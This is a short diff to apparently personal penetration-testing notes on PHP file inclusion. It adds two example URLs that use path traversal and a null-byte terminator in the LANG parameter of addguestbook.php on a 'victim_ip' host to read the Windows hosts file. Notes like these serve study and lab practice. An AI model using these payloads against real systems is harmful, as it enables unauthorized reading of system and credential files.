@@ -4,3 +4,8 @@
 ## PHP include
 * "Include" vulnerability
 ![image](https://user-images.githubusercontent.com/55306768/70602302-aae9b780-1c26-11ea-82b4-daaea6682e3d.png)
+
+To display content
+* `http://victim_ip/addguestbook.php?name=Kevin+2&comment=/&LANG=/../../../../../../windows/system32/drivers/etc/hosts%00&Submit=Submit`
+
+* `http://victim_ip/addguestbook.php?name=Kevin+2&comment=/&LANG=/windows/system32/drivers/etc/hosts%00&Submit=Submit`
